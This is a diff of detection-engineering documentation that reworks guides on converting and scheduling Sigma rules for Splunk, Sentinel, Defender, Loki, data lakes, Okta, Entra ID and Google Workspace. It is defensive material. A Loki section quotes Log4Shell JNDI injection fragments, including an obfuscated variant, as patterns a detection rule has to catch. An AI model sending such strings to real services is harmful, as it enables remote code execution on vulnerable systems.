 ### Data lake
 
 Athena, Databricks and ClickHouse hold a year or more of logs as Parquet or Delta tables and bill by the byte scanned. None of them raises alerts the way a SIEM does. Keep alerting in the SIEM. Use the lake to [retro-hunt](https://detection.studio/docs/datalake#retro-hunting-with-the-converted-predicate) a new rule over last spring's logs.
 
-The three SQL dialects treat case differently, and a plain equality on ClickHouse doesn't ignore case. A lake detection needs a scheduler around it, such as the Databricks `lakewatch` or ClickHouse `clickdetect` output formats, or EventBridge Scheduler for Athena. Objects reach S3 in batches, so the query needs a look-back longer than its interval. [SQLite](https://detection.studio/docs/sqlite) covers the first day of an incident, with a zip of exported logs and no SIEM.
+The three SQL dialects treat case differently, and a plain equality on ClickHouse doesn't ignore case. A lake detection needs a scheduler around it, such as the Databricks `lakewatch` or ClickHouse `clickdetect` output formats, or EventBridge Scheduler for Athena. Objects reach S3 in batches, so the query needs a look-back longer than its interval.
+
+- [SQLite](https://detection.studio/docs/sqlite): The first day of an incident, with a zip of exported logs and no SIEM.
 
 ### Stream-driven
 
@@ -6226,7 +6325,11 @@ Your team runs Microsoft Sentinel, Splunk or Elastic and writes most rules. Some
 | An exclusion grows to cover a subnet | [Filter files](https://detection.studio/docs/filtering) with an owner and a review date |
 | A content pack update or console edit overwrites a rule | A nightly diff of deployed rules against `main` |
 
-CI proves a rule's logic on merge, but a parser change can still break it a week later, so rerun each rule's true positive against production every week, the way an attacker would trigger it, as [testing detections](https://detection.studio/docs/testing) shows. Wait for the look-back plus the source's lag, and ticket every rule that stayed quiet. The [Sentinel](https://detection.studio/docs/sentinel), [Splunk](https://detection.studio/docs/splunk) and [Elastic](https://detection.studio/docs/elastic) guides cover scheduled rules and suppression.
+CI proves a rule's logic on merge, but a parser change can still break it a week later, so rerun each rule's true positive against production every week, the way an attacker would trigger it, as [testing detections](https://detection.studio/docs/testing) shows. Wait for the look-back plus the source's lag, and ticket every rule that stayed quiet.
+
+- [Microsoft Sentinel](https://detection.studio/docs/sentinel): Scheduled rules, with a lookup period that allows for ingestion delay.
+- [Splunk](https://detection.studio/docs/splunk): Scheduled searches and throttling in Splunk.
+- [Elastic](https://detection.studio/docs/elastic): Rule intervals, look-back and alert suppression.
 
 ### Roll your own
 
@@ -6384,11 +6487,13 @@ The Splunk tab now carries the index and sourcetype from a site pipeline as well
 > [!FIELD] Splunk Threat Research Team, 2021
 > Splunk's own detections separate exclusions the same way. The [whoami discovery detection](https://github.com/splunk/security_content/blob/develop/detections/endpoint/system_user_discovery_with_whoami.yml) in ESCU ends with a `system_user_discovery_with_whoami_filter` macro, a placeholder where each customer adds exclusions without editing the detection. Sigma filters apply the same idea across every rule and every backend.
 
-The Defender tab now shows an error instead of a query. The `microsoft_xdr` pipeline rejects the filter's `Computer` field, because its field list for `DeviceProcessEvents` has no entry for that name. You'd fix it there with `DeviceName`. [Advanced hunting](https://detection.studio/docs/defender#two-processes-per-row) covers what the pipeline accepts.
+The Defender tab now shows an error instead of a query. The `microsoft_xdr` pipeline rejects the filter's `Computer` field, because its field list for `DeviceProcessEvents` has no entry for that name. You'd fix it there with `DeviceName`.
+
+- [Two processes per row](https://detection.studio/docs/defender#two-processes-per-row): What the Advanced hunting pipeline accepts.
 
 ### A threshold
 
-A single `whoami` rarely justifies a page at night, but four different discovery commands from one user on one host within ten minutes usually is. A [correlation rule](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md) expresses that threshold and refers to the base rule by name, so the base rule stays unchanged. [Correlation and sequencing](https://detection.studio/docs/correlation) covers the other correlation types.
+A single `whoami` rarely justifies a page at night, but four different discovery commands from one user on one host within ten minutes usually is. A [correlation rule](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md) expresses that threshold and refers to the base rule by name, so the base rule stays unchanged.
 
 ```sigma live targets="splunk@splunk_windows,esql@ecs_windows" focus="22-33"
 title: Windows discovery command
@@ -6470,7 +6575,11 @@ transformations:
 ]
 ```
 
-Splunk adds `bin`, `stats dc(Image)` and a final `search value_count >= 4`, and ES|QL adds `date_trunc` buckets and `count_distinct`. The threshold now comes on the last line while the exclusions are still in the middle of the first. The replayed runs under the rule show the count at work: twenty `ipconfig.exe` launches are one distinct tool. [Password spraying](https://detection.studio/docs/deeper/spraying) has an explorer for correlation windows.
+- [Correlation and sequencing](https://detection.studio/docs/correlation): The other correlation types.
+
+Splunk adds `bin`, `stats dc(Image)` and a final `search value_count >= 4`, and ES|QL adds `date_trunc` buckets and `count_distinct`. The threshold now comes on the last line while the exclusions are still in the middle of the first. The replayed runs under the rule show the count at work: twenty `ipconfig.exe` launches are one distinct tool.
+
+- [Password spraying](https://detection.studio/docs/deeper/spraying): An explorer for correlation windows.
 
 ### Upkeep compared
 
@@ -6511,7 +6620,10 @@ A converted rule can run in Splunk every 15 minutes and return nothing because i
 
 > [!TIP] Page summary
 > - Check the seven [alerting requirements](#alerting-setup) before blaming a rule.
-> - Run `| tstats count where index=* by index, source, sourcetype` to see how Windows and Sysmon data arrive.
+> - See how Windows and Sysmon data arrive:
+>   ```spl
+>   | tstats count where index=* by index, source, sourcetype
+>   ```
 > - Convert process rules with `-p splunk_cim -f data_model` and keep Sysmon-only rules as raw searches.
 > - Start every search with a per-category macro such as `` `sigma_process_creation` `` that holds the index and sourcetype.
 > - Schedule with `dispatch.index_earliest` and a wide `dispatch.earliest_time`, after measuring lag.
@@ -6687,7 +6799,9 @@ detection:
 | `windows-audit` | `EventID=4688`, `Image` becomes `NewProcessName` | Security 4688 only. No `OriginalFileName` exists there, so that branch can't match. |
 | `splunk_cim` | `Processes.*` data model fields | You search accelerated [CIM](https://help.splunk.com/en/data-management/common-information-model/8.9/data-models/endpoint) (Common Information Model) data with `tstats`. |
 
-Use `sysmon` for raw searches and `splunk_cim` for anything that runs often, as the data model also covers every EDR (endpoint detection and response) product that feeds it. The [pipelines page](https://detection.studio/docs/data-quality/field-mapping) explains how to stack your own pipeline on top of these.
+Use `sysmon` for raw searches and `splunk_cim` for anything that runs often, as the data model also covers every EDR (endpoint detection and response) product that feeds it.
+
+- [Field mapping and normalisation](https://detection.studio/docs/data-quality/field-mapping): Stack your own pipeline on top of these.
 
 ## Data models and tstats
 
@@ -7786,7 +7900,12 @@ Source: https://detection.studio/docs/sentinel
 Microsoft Sentinel queries a Log Analytics workspace that holds whatever you connect to it, while [Defender XDR](https://detection.studio/docs/defender) queries Defender's own telemetry. You query both in KQL (Kusto Query Language) from the same portal, but their tables, retention, cost and schedules differ, so your Sigma rule needs a different pipeline for each.
 
 > [!TIP] Page summary
-> - Convert with `sigma convert -t kusto -p microsoft_xdr rules/` for Defender tables, `-p sentinel_asim` for mixed EDR (endpoint detection and response) data, and `-p azure_monitor` only for `service: security` rules.
+> - Convert with the pipeline that fits the tables. `sentinel_asim` is for mixed EDR (endpoint detection and response) data:
+>   ```bash
+>   sigma convert -t kusto -p microsoft_xdr rules/   # Defender tables
+>   sigma convert -t kusto -p sentinel_asim rules/   # mixed EDR data
+>   sigma convert -t kusto -p azure_monitor rules/   # service: security only
+>   ```
 > - Add an `ingestion_time()` filter, and set the lookup period to the measured ingestion delay plus the frequency.
 > - Keep permanent exclusions in Sigma filters, and use watchlists and automation rules only for lists that change often.
 
@@ -8221,7 +8340,10 @@ Source: https://detection.studio/docs/defender
 Microsoft Defender XDR keeps endpoint, identity and email telemetry in [Advanced Hunting](https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-overview), where you query it with KQL (Kusto Query Language). Sigma rules convert with the [Kusto backend](https://github.com/AttackIQ/pySigma-backend-kusto) and the `microsoft_xdr` [pipeline](https://detection.studio/docs/data-quality/field-mapping), but Defender's tables don't mirror the Windows event logs, so some converted rules run without an error and test the wrong column.
 
 > [!TIP] Page summary
-> - Convert with `sigma convert -t kusto -p microsoft_xdr rules/`.
+> - Convert with the Defender pipeline:
+>   ```bash
+>   sigma convert -t kusto -p microsoft_xdr rules/
+>   ```
 > - Before you deploy, check every Security log rule for a dropped `EventID` and every `cidr` rule for IPv6 ranges.
 > - Run each query over 30 days in Advanced Hunting, then promote it with `Timestamp`, `DeviceId` and `ReportId` in the output.
 
@@ -8516,7 +8638,12 @@ Advanced Hunting holds [30 days of data](https://learn.microsoft.com/en-us/defen
 > Olaf Hartong tested what Defender for Endpoint uploads and found [caps and sampling](https://medium.com/falconforce/microsoft-defender-for-endpoint-internals-0x03-mde-telemetry-unreliability-and-log-augmentation-ec6e7e5f406f) on several event types, with DLL loads sampled heavily. Treat an empty result on `DeviceImageLoadEvents` or `DeviceNetworkEvents` as "not seen", and anchor important rules on `DeviceProcessEvents`.
 
 > [!TIP] Check audit policy before blaming a rule
-> Some Defender for Endpoint telemetry comes from Windows' own event logging, so a Group Policy audit setting on one OU can leave those hosts without rows your rule needs. FalconForce's [audit settings write-up](https://medium.com/falconforce/microsoft-defender-for-endpoint-internals-0x02-audit-settings-and-telemetry-1d0af3ebfb27) compares the required settings with the Windows defaults and shares a script to check them. When a converted rule is silent on one business unit and fires elsewhere, run `DeviceEvents | summarize count() by ActionType, DeviceName` for that OU's hosts against a healthy OU before you touch the Sigma logic.
+> Some Defender for Endpoint telemetry comes from Windows' own event logging, so a Group Policy audit setting on one OU can leave those hosts without rows your rule needs. FalconForce's [audit settings write-up](https://medium.com/falconforce/microsoft-defender-for-endpoint-internals-0x02-audit-settings-and-telemetry-1d0af3ebfb27) compares the required settings with the Windows defaults and shares a script to check them. When a converted rule is silent on one business unit and fires elsewhere, compare that OU's hosts with a healthy OU before you touch the Sigma logic:
+>
+> ```kql
+> DeviceEvents
+> | summarize count() by ActionType, DeviceName
+> ```
 
 ## References
 
@@ -8857,7 +8984,9 @@ You want the heredoc because CQL regexes are full of backslashes, and a heredoc 
 
 The guardrail notification says that the platform deactivated the rule. That happens at 50 outcomes for a rule that runs more than once a day, and at 100 for any other. The `summary` trigger mode above writes one outcome per run, while `verbose` writes one per matching result, so a noisy rule in `verbose` mode can be off after its first run. Send guardrail notifications to the detection engineering channel rather than to the security operations centre (SOC).
 
-Set the lookback 15 minutes longer than the interval, so an event that reaches the cloud late still falls inside the next window. [Late events](https://detection.studio/docs/time#late-events) explains the overlap. The provider's `use_ingest_time` flag searches by arrival instead, at the cost of alert timestamps that differ from the host's.
+Set the lookback 15 minutes longer than the interval, so an event that reaches the cloud late still falls inside the next window. The provider's `use_ingest_time` flag searches by arrival instead, at the cost of alert timestamps that differ from the host's.
+
+- [Late events](https://detection.studio/docs/time#late-events): Why the windows overlap.
 
 ## Falcon Data Replicator exports
 
@@ -9204,7 +9333,9 @@ The ruler can also tell you when a source goes quiet, which a rule that counts m
 absent_over_time({service_name="sshd"}[15m])
 ```
 
-It returns 1 once the stream has written nothing for 15 minutes, which catches a dead Alloy agent. [Silent hosts](https://detection.studio/docs/deeper/silent-hosts) covers the check on other SIEMs.
+It returns 1 once the stream has written nothing for 15 minutes, which catches a dead Alloy agent.
+
+- [Silent hosts](https://detection.studio/docs/deeper/silent-hosts): The same check on other SIEMs.
 
 ### Correlation rules
 
@@ -9226,7 +9357,9 @@ In application logs the attacker writes the text you match, and the application 
 > [!FIELD] Florian Roth, 2021
 > During Log4Shell, Florian Roth's [log4shell-detector](https://github.com/Neo23x0/log4shell-detector) checked log files for the characters of `${jndi:ldap:` in order, with anything in between. His reasoning was that the string can be obfuscated in so many ways that no reasonable regular expression covers them all. A Loki rule for `|= "${jndi:"` misses `${${lower:j}ndi:` for the same reason.
 
-On Loki, match the structure of the attack instead of its spelling, such as a `${` nested inside another `${`. [Carets and quotes](https://detection.studio/docs/deeper/obfuscation) covers the same problem for Windows command lines, with regular expressions that still match after the escaping.
+On Loki, match the structure of the attack instead of its spelling, such as a `${` nested inside another `${`.
+
+- [Carets and quotes](https://detection.studio/docs/deeper/obfuscation): The same problem in Windows command lines, with regular expressions that still match.
 
 ## References
 
@@ -9445,7 +9578,15 @@ postprocessing:
       SELECT * FROM ({{ query }}) WHERE time_dt > current_timestamp - INTERVAL '75' MINUTE
 ```
 
-With the page pipeline above, the CloudTrail rule becomes `SELECT * FROM (SELECT * FROM amazon_security_lake_table_eu_west_1_cloud_trail_mgmt_2_0 WHERE ...) WHERE time_dt > ...`. The subquery keeps a rule's top-level `OR` from swallowing the time filter, which appending `AND time_dt > ...` to the query text would do. Run `EXPLAIN` on one converted query to confirm the scan stays inside the partitions you expect.
+With the page pipeline above, the CloudTrail rule becomes:
+
+```sql
+SELECT * FROM (
+  SELECT * FROM amazon_security_lake_table_eu_west_1_cloud_trail_mgmt_2_0 WHERE ...
+) WHERE time_dt > ...
+```
+
+The subquery keeps a rule's top-level `OR` from swallowing the time filter, which appending `AND time_dt > ...` to the query text would do. Run `EXPLAIN` on one converted query to confirm the scan stays inside the partitions you expect.
 
 ## Twenty SigmaHQ rules
 
@@ -10070,12 +10211,14 @@ Whoami with /all (1b0d3c6e-5a2f-4c8e-9d1b-7f3a2c4e6d10): NO MATCH
 
 Adding `-p ecs_windows` maps both fields to ECS names. For the whole rule folder, start the daemon with `--observe-fields` and read `/api/v1/fields/missing` after a day. It lists the fields your rules read and your events don't carry, with the rules that need each one.
 
-EVTX files and raw syslog need a further step before SigmaHQ rules match them.
+EVTX files keep their fields under `Event.EventData`. SigmaHQ's own `whoami /priv` recording matches nothing until a filter lifts them out.
 
-| Input | What you get | Fix |
-| --- | --- | --- |
-| EVTX files | Fields sit under `Event.EventData`, so SigmaHQ's own `whoami /priv` recording matches nothing | `--jq '.Event \| .EventData + {EventID: .System.EventID, Channel: .System.Channel}'` |
-| Syslog lines | `hostname`, `appname` and the text, with no user or address field | Extract `src_ip` and `user` in the shipper before a [correlation](https://detection.studio/docs/correlation) groups by them |
+```bash
+rsigma engine eval -r rules/windows/ -e @recording.evtx \
+  --jq '.Event | .EventData + {EventID: .System.EventID, Channel: .System.Channel}'
+```
+
+A raw syslog line gives you `hostname`, `appname` and the text, with no user or address field. Extract `src_ip` and `user` in the shipper before a [correlation](https://detection.studio/docs/correlation) groups by them.
 
 ## Correlation state
 
@@ -10187,7 +10330,9 @@ rsigma rule backtest -r rules/ --corpus tests/ \
   --expectations expectations.yml --junit backtest.xml
 ```
 
-The last entry is there because a backtest counts matches of the base rule, which the daemon keeps to itself. Without it the run fails with five unexpected fires. Both commands exit with an error code that stops a pull request, and [Automated testing](https://detection.studio/docs/detection-as-code/testing) covers the rest of the workflow.
+The last entry is there because a backtest counts matches of the base rule, which the daemon keeps to itself. Without it the run fails with five unexpected fires. Both commands exit with an error code that stops a pull request.
+
+- [Automated testing](https://detection.studio/docs/detection-as-code/testing): Test layers and a pull request workflow for a rule repository.
 
 These tests prove the rule on RSigma. If the same rules also deploy to Splunk or Sentinel, test the [converted query](https://detection.studio/docs/platforms#sigma-and-native-queries) there as well.
 
@@ -10390,7 +10535,11 @@ filter:
   condition: not selection
 ```
 
-`rules: any` applies the filter to every rule with a matching log source, so each converted expression ends in `and not (starts_with(lower(http.user_agent), "contosouptime/") and ip.src in {192.0.2.0/28})`.
+`rules: any` applies the filter to every rule with a matching log source. Each converted expression then ends with it:
+
+```text
+and not (starts_with(lower(http.user_agent), "contosouptime/") and ip.src in {192.0.2.0/28})
+```
 
 ### Deploy with Terraform
 
@@ -10447,7 +10596,11 @@ terraform {
 }
 ```
 
-The provider reads `CLOUDFLARE_API_TOKEN` from the environment. Keep state in a remote backend, as a fresh state on every run tries to create the zone's entry point again and fails. If the zone already has custom rules, [import](https://github.com/cloudflare/terraform-provider-cloudflare/blob/main/docs/resources/ruleset.md#import) the entry point once with `terraform import cloudflare_ruleset.sigma_custom_rules zones/<zone_id>/<ruleset_id>`.
+The provider reads `CLOUDFLARE_API_TOKEN` from the environment. Keep state in a remote backend, as a fresh state on every run tries to create the zone's entry point again and fails. The same happens when the zone already has custom rules. In that case, [import](https://github.com/cloudflare/terraform-provider-cloudflare/blob/main/docs/resources/ruleset.md#import) the entry point once:
+
+```bash
+terraform import cloudflare_ruleset.sigma_custom_rules zones/<zone_id>/<ruleset_id>
+```
 
 The workflow converts and plans on every pull request, and only applies from `main`.
 
@@ -10687,7 +10840,9 @@ Restart-Service SplunkForwarder
 > [!TIP] Read-only is enough
 > Splunk's installer also offers `SeSecurityPrivilege`, which lets the forwarder clear the Security log as well as read it. Splunk recommends Event Log Readers if you don't want that.
 
-`renderXml` also changes the source name from `WinEventLog:` to `XmlWinEventLog:`, so pick one format for the whole estate. [Windows data in Splunk](https://detection.studio/docs/splunk#windows-data-in-splunk) covers what each format does to your rules.
+`renderXml` also changes the source name from `WinEventLog:` to `XmlWinEventLog:`, so pick one format for the whole estate.
+
+- [Windows data in Splunk](https://detection.studio/docs/splunk#windows-data-in-splunk): What each format does to your rules.
 
 ## Elastic Agent
 
@@ -10760,7 +10915,10 @@ FROM logs-system.security-*
 | SORT missing DESC
 ```
 
-Clearing a log restarts its numbers, which shows up as one huge gap, so check that host for 1102 before you blame the agent. Silent hosts aren't in these results at all. [Hosts that stopped sending](https://detection.studio/docs/deeper/silent-hosts#hosts-that-stopped-sending) has that search, and [a baseline per source](https://detection.studio/docs/data-quality/validation#a-baseline-per-source) catches a fleet-wide drop.
+Clearing a log restarts its numbers, which shows up as one huge gap, so check that host for 1102 before you blame the agent. Silent hosts aren't in these results at all.
+
+- [Hosts that stopped sending](https://detection.studio/docs/deeper/silent-hosts#hosts-that-stopped-sending): The search for hosts missing from these results.
+- [A baseline per source](https://detection.studio/docs/data-quality/validation#a-baseline-per-source): Catch a drop across the whole fleet.
 
 > [!TIP] Prove it with one command
 > Run `whoami /all` on a test host in each site and search for its command line in the SIEM. It tests the audit policy, the agent and the field mapping together. Schedule it, and [alert when it doesn't arrive](https://detection.studio/docs/health).
@@ -11410,7 +11568,10 @@ You've got three ways to get events out of Okta, and they fail in different ways
 | Log Streaming to Amazon EventBridge or Splunk Cloud | Seconds | Okta makes [two delivery attempts](https://help.okta.com/en-us/content/topics/reports/log-streaming/about-log-streams.htm), then deactivates the stream until an admin turns it back on. It can't replay the gap, so alert on `system.log_stream.lifecycle.deactivate` from a second source |
 | Event hooks | Seconds | One retry after a 3-second timeout, and only a subset of event types |
 
-Polling is the copy you should trust. Okta's docs define a polling request as one with no `until` and `sortOrder=ASCENDING`, which returns every event in the order Okta committed it, and they tell you to follow the `next` link instead of paging with `since` and `until`, as that skips or repeats events. The [API and webhook sources](https://detection.studio/docs/coverage/telemetry#api-and-webhook-sources) section covers cursors, checkpoints and 429s for every SaaS source, so set your look-back from it and from [Late events](https://detection.studio/docs/time#late-events).
+Polling is the copy you should trust. Okta's docs define a polling request as one with no `until` and `sortOrder=ASCENDING`, which returns every event in the order Okta committed it, and they tell you to follow the `next` link instead of paging with `since` and `until`, as that skips or repeats events.
+
+- [API and webhook sources](https://detection.studio/docs/coverage/telemetry#api-and-webhook-sources): Cursors, checkpoints and 429s when you poll an API.
+- [Late events](https://detection.studio/docs/time#late-events): Set the rule's look-back past the delay.
 
 Integrations for each SIEM poll for you. Splunk's add-on writes the sourcetype `OktaIM2:log`, Elastic's integration writes `logs-okta.system-*`, and Microsoft Sentinel's content hub has an Okta Single Sign-On solution. Give the collector its own API token. Okta's rate limit buckets are shared by every client in the org that calls the same endpoint, so a separate token at least tells you, through `transaction.detail.requestApiTokenId`, which integration used up the quota. Okta writes `system.org.rate_limit.warning` and `system.org.rate_limit.violation` to the System Log when that happens, so alert on those too.
 
@@ -11432,7 +11593,7 @@ Rules that read it: [MFA push fatigue](https://detection.studio/docs/deeper/mfa-
 
 ## Fields and the Sigma logsource
 
-Sigma's Okta rules use `product: okta` and `service: okta`, with field names written as dotted paths into Okta's JSON. Splunk keeps those names, and Elastic renames them, so you'll need a [pipeline](https://detection.studio/docs/data-quality/field-mapping) for Elastic. [Okta System Log hunts](https://detection.studio/docs/deeper/saas-hunting) shows a pipeline for each SIEM.
+Sigma's Okta rules use `product: okta` and `service: okta`, with field names written as dotted paths into Okta's JSON. Splunk keeps those names, and Elastic renames them, so you'll need a [pipeline](https://detection.studio/docs/data-quality/field-mapping) for Elastic.
 
 | Okta field | Elastic field | Use it for |
 | --- | --- | --- |
@@ -11445,6 +11606,8 @@ Sigma's Okta rules use `product: okta` and `service: okta`, with field names wri
 | `debugContext.debugData` | `okta.debug_context.debug_data` | Request URI, risk and behaviour scores |
 | `target` | `okta.target` | An array of the objects changed, so filter on it with care |
 | `transaction.detail.requestApiTokenId` | `okta.transaction.detail.request_api_token_id` | The API token behind an automated change |
+
+- [Okta System Log hunts](https://detection.studio/docs/deeper/saas-hunting): A pipeline for each SIEM.
 
 `authenticationContext.externalSessionId` is the field you'll want first in an incident. Every action in one admin session carries the same value, so one search returns each action a hijacked session took.
 
@@ -11469,13 +11632,11 @@ Admin session binding ends an admin console session when requests arrive from a 
 
 Start from the Okta IDaaS STIG even if you don't work for the US government. Okta wrote it with DISA, each check names the Admin Console setting it tests, and version 1.1 added network and non-human identity checks. Run HealthInsight next to see which of those your tenant fails today.
 
-<Cards>
-<Card title="DISA: Okta IDaaS STIG" icon="shield" href="https://www.stigviewer.com/stigs/okta_identity_as_a_service_idaas">The checklist Okta and DISA published in 2025. Read the high-severity findings first, then the session and lockout checks.</Card>
-<Card title="Okta Security: STIG update for non-human identities" icon="shield" href="https://sec.okta.com/articles/2026/02/okta-STIG-hardening-nhi/">Okta's notes on the STIG revision. Read the API token and service app sections, as those are the credentials attackers reuse after a breach.</Card>
-<Card title="Okta Help: HealthInsight tasks" icon="shield" href="https://help.okta.com/oie/en-us/Content/topics/security/healthinsight/healthinsight-security-task-recomendations.htm">The settings Okta audits under Security, HealthInsight, each rated for security and end-user impact. Start with the tasks that change sign-on policy.</Card>
-<Card title="Okta Security: Protecting admin sessions" icon="shield" href="https://sec.okta.com/protectingadminsessions">Okta's own guide for admin accounts after the 2023 support breach. Read the admin session binding and protected actions sections.</Card>
-<Card title="CISA: Phishing-resistant MFA" icon="shield" href="https://cisa.gov/sites/default/files/publications/fact-sheet-implementing-phishing-resistant-mfa-508c.pdf">The 2022 fact sheet on FIDO and PKI authenticators. Read the section on which accounts to move first.</Card>
-</Cards>
+- [DISA: Okta IDaaS STIG](https://www.stigviewer.com/stigs/okta_identity_as_a_service_idaas): The checklist Okta and DISA published in 2025. Read the high-severity findings first, then the session and lockout checks.
+- [Okta Security: STIG update for non-human identities](https://sec.okta.com/articles/2026/02/okta-STIG-hardening-nhi/): Okta's notes on the STIG revision. Read the API token and service app sections, as those are the credentials attackers reuse after a breach.
+- [Okta Help: HealthInsight tasks](https://help.okta.com/oie/en-us/Content/topics/security/healthinsight/healthinsight-security-task-recomendations.htm): The settings Okta audits under Security, HealthInsight, each rated for security and end-user impact. Start with the tasks that change sign-on policy.
+- [Okta Security: Protecting admin sessions](https://sec.okta.com/protectingadminsessions): Okta's own guide for admin accounts after the 2023 support breach. Read the admin session binding and protected actions sections.
+- [CISA: Phishing-resistant MFA](https://cisa.gov/sites/default/files/publications/fact-sheet-implementing-phishing-resistant-mfa-508c.pdf): The 2022 fact sheet on FIDO and PKI authenticators. Read the section on which accounts to move first.
 
 Settings the table above doesn't cover:
 
@@ -11659,7 +11820,10 @@ Source: https://detection.studio/docs/sources/entra-id
 > - Alert on every Conditional Access, PIM setting, cross-tenant access and authorization policy change, and exclude your policy-as-code service principal with a filter file.
 > - Alert on any sign-in by an emergency access account.
 
-Entra ID decides who gets into Microsoft 365, Azure and every app you've federated to it. An attacker with Global Administrator or Conditional Access Administrator rights can exclude their own account from MFA, add a federated domain, or grant a malicious app tenant-wide consent, and each of those writes a single row to `AuditLogs`. The sign-in logs show the token theft and device code phishing that come first. [Log sources](https://detection.studio/docs/coverage/telemetry) covers the collection problems all SaaS sources share, and [Okta](https://detection.studio/docs/sources/okta) is the same page for the other big identity provider.
+Entra ID decides who gets into Microsoft 365, Azure and every app you've federated to it. An attacker with Global Administrator or Conditional Access Administrator rights can exclude their own account from MFA, add a federated domain, or grant a malicious app tenant-wide consent, and each of those writes a single row to `AuditLogs`. The sign-in logs show the token theft and device code phishing that come first.
+
+- [Telemetry requirements](https://detection.studio/docs/coverage/telemetry): Collection problems all SaaS sources share.
+- [Okta](https://detection.studio/docs/sources/okta): The same page for the other big identity provider.
 
 ## Collecting the Entra ID logs
 
@@ -11759,13 +11923,11 @@ Microsoft's emergency access guidance asks for two or more cloud-only accounts o
 
 Start from CISA's SCuBA baseline. Each control has an ID you can put in a rule's `references`, and ScubaGear checks your tenant against it. Use ASD's Blueprint when you want the exact setting value for a policy SCuBA only names.
 
-<Cards>
-<Card title="CISA: SCuBA Entra ID baseline" icon="shield" href="https://github.com/cisagov/ScubaGear/blob/main/PowerShell/ScubaGear/baselines/aad.md">Numbered controls for Conditional Access, MFA, PIM, app consent and guests. Read sections 2, 3 and 7 first, as they cover risky sign-ins, MFA methods and privileged roles.</Card>
-<Card title="ASD Blueprint: Entra ID configuration" icon="shield" href="https://blueprint.asd.gov.au/configuration/entra-id">ASD's as-built settings for an Entra ID tenant on Microsoft 365 E5. Read the protection pages for authentication methods, Identity Protection and Conditional Access.</Card>
-<Card title="ASD Blueprint: Authentication hardening" icon="shield" href="https://blueprint.asd.gov.au/security-and-governance/system-security-plan/system-hardening-authentication/">The authentication controls mapped to the ISM, including legacy auth, phishing-resistant MFA and account lockout. Read the sign-in logging controls first.</Card>
-<Card title="CIS: Microsoft 365 Foundations Benchmark" icon="shield" href="https://www.cisecurity.org/benchmark/microsoft_365">Level 1 and Level 2 recommendations for the whole Microsoft 365 tenant, free as a PDF for non-commercial use. Read the Entra admin center section first.</Card>
-<Card title="Microsoft: Conditional Access templates" icon="shield" href="https://github.com/MicrosoftDocs/entra-docs/blob/main/docs/identity/conditional-access/concept-conditional-access-policy-common.md">Microsoft's ready-made policies, grouped by identity, device and emerging threat. Read the policy list first, then compare it with the policies in your tenant.</Card>
-</Cards>
+- [CISA: SCuBA Entra ID baseline](https://github.com/cisagov/ScubaGear/blob/main/PowerShell/ScubaGear/baselines/aad.md): Numbered controls for Conditional Access, MFA, PIM, app consent and guests. Read sections 2, 3 and 7 first, as they cover risky sign-ins, MFA methods and privileged roles.
+- [ASD Blueprint: Entra ID configuration](https://blueprint.asd.gov.au/configuration/entra-id): ASD's as-built settings for an Entra ID tenant on Microsoft 365 E5. Read the protection pages for authentication methods, Identity Protection and Conditional Access.
+- [ASD Blueprint: Authentication hardening](https://blueprint.asd.gov.au/security-and-governance/system-security-plan/system-hardening-authentication/): The authentication controls mapped to the ISM, including legacy auth, phishing-resistant MFA and account lockout. Read the sign-in logging controls first.
+- [CIS: Microsoft 365 Foundations Benchmark](https://www.cisecurity.org/benchmark/microsoft_365): Level 1 and Level 2 recommendations for the whole Microsoft 365 tenant, free as a PDF for non-commercial use. Read the Entra admin center section first.
+- [Microsoft: Conditional Access templates](https://github.com/MicrosoftDocs/entra-docs/blob/main/docs/identity/conditional-access/concept-conditional-access-policy-common.md): Microsoft's ready-made policies, grouped by identity, device and emerging threat. Read the policy list first, then compare it with the policies in your tenant.
 
 Settings the table above doesn't cover:
 
@@ -12050,7 +12212,9 @@ You've got four ways to get Workspace audit events out, and they differ in delay
 
 Poll the Reports API with your SIEM's integration and treat it as your source of truth. Splunk's Add-on for Google Workspace (Splunkbase app 5556) writes sourcetypes such as `gws:reports:login`. Elastic's integration writes one data stream per application, such as `logs-google_workspace.admin-*`. Give the integration a service account with domain-wide delegation for the read-only reports scope and nothing else, and record its client ID. An attacker who adds scopes to it shows up as `AUTHORIZE_API_CLIENT_ACCESS` (see the hardening table).
 
-Lag is the problem you'll hit first. Google publishes each application's events after a delay that depends on the application. Elastic's detection rules for Workspace warn of lag "ranging from minutes up to 3 days". Elastic's integration holds back every request window by its `Lag Time` setting, 2 hours by default, and collects newer events on a later run. Your rules need the same allowance. Elastic's own Workspace rules run every 10 minutes over a 130-minute window, so copy that shape and read [Late events](https://detection.studio/docs/time#late-events) before you shorten it. The [API and webhook sources](https://detection.studio/docs/coverage/telemetry#api-and-webhook-sources) section covers checkpoints and 429s for every SaaS source.
+Lag is the problem you'll hit first. Google publishes each application's events after a delay that depends on the application. Elastic's detection rules for Workspace warn of lag "ranging from minutes up to 3 days". Elastic's integration holds back every request window by its `Lag Time` setting, 2 hours by default, and collects newer events on a later run. Your rules need the same allowance. Elastic's own Workspace rules run every 10 minutes over a 130-minute window, so copy that shape and read [Late events](https://detection.studio/docs/time#late-events) before you shorten it.
+
+- [API and webhook sources](https://detection.studio/docs/coverage/telemetry#api-and-webhook-sources): Cursors, checkpoints and 429s when you poll an API.
 
 Google's help centre lists most audit events as kept for about six months, and you can't change it. That's shorter than CISA's 12-month requirement, so the SIEM copy is the one your incident responders will rely on.
 
@@ -12104,18 +12268,18 @@ The controls below come from CISA's Secure Cloud Business Applications (SCuBA) b
 | Automatic forwarding and mail delegation off (GWS.GMAIL.11.1, 1.1) | `CHANGE_EMAIL_SETTING`, `CHANGE_GMAIL_SETTING` (admin), `email_forwarding_out_of_domain` (login) |
 | POP and IMAP off (GWS.GMAIL.9.1) | `CHANGE_EMAIL_SETTING` |
 
-Page on every `AUTHORIZE_API_CLIENT_ACCESS`. A client with domain-wide delegation can act as any user in the tenant for the scopes it holds, without that user's password or 2SV. That makes it the Workspace version of a [golden SAML](https://detection.studio/docs/deeper/golden-saml) certificate. For user-granted OAuth apps, [Illicit OAuth consent](https://detection.studio/docs/deeper/oauth-consent) has the method, written for Entra ID. The `token` application's `authorize` event carries the same `client_id`, `app_name` and scope list.
